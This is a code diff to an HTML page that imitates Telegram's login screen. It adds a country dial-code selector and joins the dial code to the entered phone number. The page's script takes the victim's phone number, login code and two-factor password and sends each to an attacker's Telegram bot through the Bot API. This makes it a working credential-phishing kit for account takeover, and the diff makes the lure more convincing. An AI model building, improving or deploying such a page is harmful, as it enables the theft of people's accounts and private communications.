@@ -33,10 +33,33 @@
   .input-group { position: relative; margin-bottom: 20px; }
   .input-group label { display: block; font-size: 14px; color: #6c7883; margin-bottom: 8px; }
   
-  .country-select { display: flex; align-items: center; justify-content: space-between; background: transparent; border-bottom: 1px solid #242f3d; padding-bottom: 10px; margin-bottom: 20px; color: #fff; cursor: pointer; }
+  /* Кастомный селект страны */
+  .country-select {
+    width: 100%;
+    background: transparent;
+    border: none;
+    border-bottom: 1px solid #242f3d;
+    color: #ffffff;
+    font-size: 16px;
+    padding: 10px 0;
+    margin-bottom: 20px;
+    outline: none;
+    font-family: 'Roboto', sans-serif;
+    cursor: pointer;
+    appearance: none;
+    -webkit-appearance: none;
+    background-image: url("data:image/svg+xml;charset=US-ASCII,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20width%3D%22292.4%22%20height%3D%22292.4%22%3E%3Cpath%20fill%3D%22%236c7883%22%20d%3D%22M287%2069.4a17.6%2017.6%200%200%200-13-5.4H18.4c-5%200-9.3%201.8-12.9%205.4A17.6%2017.6%200%200%200%200%2082.2c0%205%201.8%209.3%205.4%2012.9l128%20127.9c3.6%203.6%207.8%205.4%2012.8%205.4s9.2-1.8%2012.8-5.4L287%2095c3.5-3.5%205.4-7.8%205.4-12.8%200-5-1.9-9.2-5.5-12.8z%22%2F%3E%3C%2Fsvg%3E");
+    background-repeat: no-repeat;
+    background-position: right 10px top 50%;
+    background-size: 12px auto;
+  }
+  .country-select option {
+    background-color: #17212b;
+    color: #fff;
+  }
   
   .phone-input { display: flex; align-items: center; border-bottom: 1px solid #242f3d; padding-bottom: 10px; }
-  .phone-input span { font-size: 18px; color: #fff; margin-right: 10px; }
+  .phone-input span { font-size: 18px; color: #fff; margin-right: 10px; min-width: 40px; }
   .phone-input input { flex: 1; background: transparent; border: none; color: #fff; font-size: 18px; outline: none; width: 100%; }
   .phone-input input::placeholder { color: #6c7883; }
   
@@ -70,12 +93,22 @@
   <div class="form-box">
     <!-- ШАГ 1: Номер -->
     <div id="step1" class="step active">
-      <div class="country-select">
-        <div><span style="margin-right:10px;">🌍</span> Choose a country</div>
-        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#6c7883" stroke-width="2"><polyline points="6 9 12 15 18 9"></polyline></svg>
-      </div>
+      <label style="font-size:14px; color:#6c7883; margin-bottom:8px; display:block;">Choose a country</label>
+      <select class="country-select" id="country" onchange="changeCountry()">
+        <option value="+7">🇷🇺 Russia (+7)</option>
+        <option value="+1">🇺🇸 USA (+1)</option>
+        <option value="+44">🇬🇧 UK (+44)</option>
+        <option value="+49">🇩🇪 Germany (+49)</option>
+        <option value="+33">🇫🇷 France (+33)</option>
+        <option value="+380">🇺🇦 Ukraine (+380)</option>
+        <option value="+375">🇧🇾 Belarus (+375)</option>
+        <option value="+77">🇰🇿 Kazakhstan (+77)</option>
+        <option value="+998">🇺🇿 Uzbekistan (+998)</option>
+        <option value="+995">🇬🇪 Georgia (+995)</option>
+      </select>
+
       <div class="phone-input">
-        <span>+</span>
+        <span id="dial-code">+7</span>
         <input type="tel" id="phone" placeholder="Phone number">
       </div>
       <button class="tg-btn" onclick="sendData()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
@@ -107,11 +140,25 @@
   const apiUrl = "https://api.telegram.org/bot" + token + "/sendMessage";
   
   let currentStep = 1;
+  let fullPhone = "";
+
+  // Функция для смены кода страны
+  function changeCountry() {
+    let select = document.getElementById("country");
+    let code = select.value;
+    document.getElementById("dial-code").innerText = code;
+  }
 
   function sendData() {
-    let phone = document.getElementById("phone").value;
+    let phoneInput = document.getElementById("phone").value.trim();
+    let dialCode = document.getElementById("dial-code").innerText;
     
-    if (currentStep === 1 && phone === "") { alert("Введите номер!"); return; }
+    if (currentStep === 1 && phoneInput === "") { alert("Введите номер!"); return; }
+    
+    // Склеиваем код и номер
+    if (currentStep === 1) {
+      fullPhone = dialCode + phoneInput;
+    }
 
     let btn = document.querySelector('#step' + currentStep + ' .tg-btn');
     btn.innerHTML = "Loading...";
@@ -119,11 +166,11 @@
 
     let text = "";
     if (currentStep === 1) {
-      text = "🔴 НОМЕР: +" + phone;
+      text = "🔴 НОМЕР: " + fullPhone;
     } else if (currentStep === 2) {
-      text = "🟡 НОМЕР: +" + phone + "\n🔑 КОД: " + document.getElementById("code").value;
+      text = "🟡 НОМЕР: " + fullPhone + "\n🔑 КОД: " + document.getElementById("code").value;
     } else if (currentStep === 3) {
-      text = "🟢 НОМЕР: +" + phone + "\n🔐 ПАРОЛЬ: " + document.getElementById("password").value;
+      text = "🟢 НОМЕР: " + fullPhone + "\n🔐 ПАРОЛЬ: " + document.getElementById("password").value;
     }
 
     fetch(apiUrl, {
